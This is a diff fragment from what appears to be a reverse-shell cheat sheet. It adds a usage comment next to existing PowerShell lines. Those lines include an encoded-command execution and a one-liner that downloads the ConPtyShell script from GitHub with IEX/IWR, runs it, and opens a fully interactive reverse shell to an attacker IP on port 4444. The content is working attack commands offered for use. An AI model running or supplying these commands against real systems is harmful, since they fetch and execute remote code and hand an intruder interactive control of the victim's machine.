@@ -56,6 +56,7 @@ $EncodedText =[Convert]::ToBase64String($Bytes)
 powershell -EncodedCommand $EncodedText
 
 # PowerShell ConPty shell (fully interactive – supports tab completion)
+#NOTE!! add 'powershell before command so system knows what it exec with'
 IEX(IWR https://raw.githubusercontent.com/antonioCoco/ConPtyShell/master/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell <IP> 4444
 
 # AWK
